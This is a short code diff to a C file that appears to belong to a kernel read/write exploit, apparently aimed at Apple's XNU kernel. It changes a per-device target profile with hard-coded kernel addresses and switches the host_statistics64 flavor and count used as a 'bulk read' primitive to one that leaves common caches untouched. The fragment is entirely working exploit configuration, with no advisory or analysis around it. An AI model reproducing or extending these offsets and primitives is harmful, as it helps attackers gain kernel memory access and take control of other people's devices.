@@ -394,12 +394,14 @@ static const KRWTargetProfile kProfiles[] = {
         .hostVMInfo64ControlBase = 0xfffffff00b714128ULL,
         .hostVMInfo64DataBase = 0xfffffff00b802030ULL,
         .hostVMInfo64Size = 0x1a0,
-        // host_statistics64 flavor 3/count 4 selects slot 7. Flavor 5/count
-        // 12 selects slot 2 and observes slot 7's backing-pointer field.
-        .bulkReadControlBase = 0xfffffff00b714218ULL,
-        .bulkReadDataBase = 0xfffffff00b8022ccULL,
-        .bulkReadFlavor = 3,
-        .bulkReadCount = 4,
+        // host_statistics64 flavor 6/count 26 (HOST_EXPIRED_TASK_INFO v2)
+        // selects slot 9, a rare flavor with a 104-byte cached window. The
+        // standing VM_INFO64/CPU_LOAD caches stay untouched. Flavor 5/count
+        // 12 selects slot 2 and observes slot 9's backing-pointer field.
+        .bulkReadControlBase = 0xfffffff00b714268ULL,
+        .bulkReadDataBase = 0xfffffff00b802310ULL,
+        .bulkReadFlavor = 6,
+        .bulkReadCount = 26,
         .bulkReadAckControlBase = 0xfffffff00b714150ULL,
         .bulkReadAckDataBase = 0xfffffff00b8021d0ULL,
         .bulkReadAckFlavor = 5,
